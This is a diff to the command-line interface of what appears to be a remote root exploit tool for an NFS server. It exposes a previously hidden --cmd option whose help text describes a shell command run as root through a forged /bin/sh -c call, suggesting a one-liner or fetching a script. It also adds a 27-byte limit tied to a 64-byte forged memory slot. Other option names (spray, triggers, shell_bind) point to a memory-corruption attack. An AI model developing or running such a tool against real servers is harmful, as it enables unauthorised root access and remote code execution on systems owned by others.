@@ -529,9 +529,11 @@ attacker needs no local file on the server.
     g.add_argument("--export", default=None, metavar="DIR",
                    help="server-side export directory (default /srv/nfs/shared); "
                         "the helper and the proof/config files live there")
-    g.add_argument("--cmd", default=None,
-                   help="helper command written by the root callback "
-                        "(default /srv/nfs/shared/x)")
+    g.add_argument("--cmd", default=None, metavar="SH_CMD",
+                   help="shell command run as root by the forged /bin/sh -c "
+                        "(max 27 bytes; default <export>/x, i.e. the uploaded "
+                        "helper). No upload needed: run a server one-liner or "
+                        "fetch a script")
     g.add_argument("--proof", default=None,
                    help="proof file path (default /srv/nfs/shared/p)")
     g.add_argument("--retries", type=int, default=None,
@@ -598,7 +600,7 @@ attacker needs no local file on the server.
     # hidden (they are documented in README/experiments, not in --help).
     hidden = {
         "cached", "slots", "nsessions", "datalen", "tag_len", "spray",
-        "triggers", "scan_all", "slide", "init_groups", "out_dir", "cmd",
+        "triggers", "scan_all", "slide", "init_groups", "out_dir",
         "proof", "retries", "retry_trigger", "no_trigger", "pre", "filler",
         "warmup", "no_impl_names", "shell_bind", "shell_timeout",
         "shell_cfg", "boot_id", "jsonl", "rpc_timeout", "kc", "slide_force",
@@ -731,6 +733,10 @@ def main(argv=None):
         if args.proof is None:
             args.proof = export_dir + "/p"
         env["TF_EXPORT_DIR"] = applied["TF_EXPORT_DIR"] = export_dir
+    if args.cmd is not None and len(args.cmd.encode()) > 27:
+        parser.error("--cmd is limited to 27 bytes (the /bin/sh -c argument "
+                     "lives in one 64-byte forged slot); use a short "
+                     "one-liner or fetch a script")
     mapping = {
         "TF_PAYLOAD": "shell" if shell_mode else None,
         "TF_CMD": args.cmd,
